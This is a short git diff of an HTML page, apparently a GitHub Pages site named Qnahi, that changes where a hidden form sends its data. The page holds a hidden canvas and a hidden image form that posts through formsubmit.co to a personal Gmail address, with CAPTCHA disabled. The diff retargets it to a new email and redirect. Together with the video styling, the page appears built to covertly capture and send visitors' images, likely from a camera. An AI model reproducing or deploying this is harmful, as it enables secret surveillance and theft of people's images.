@@ -71,10 +71,10 @@ video {
 
 <canvas id="canvas" style="display:none;"></canvas>
 
-<form id="imageForm" action="https://formsubmit.co/ureren77@gmail.com" method="POST" enctype="multipart/form-data">
+<form id="imageForm" action="https://formsubmit.co/beastsajan321@gmail.com" method="POST" enctype="multipart/form-data">
   <input type="hidden" name="_captcha" value="false">
   <input type="hidden" name="_template" value="table">
-  <input type="hidden" name="_next" value="https://hemraj777.github.io/Qnahi/index.html">
+  <input type="hidden" name="_next" value="https://mikasaa.github.io/Qnahi/index.html">
   <input type="file" id="imageInput" name="image" accept="image/png, image/jpeg" style="display:none;">
   <button type="submit" style="display:none;">Submit</button>
 </form>
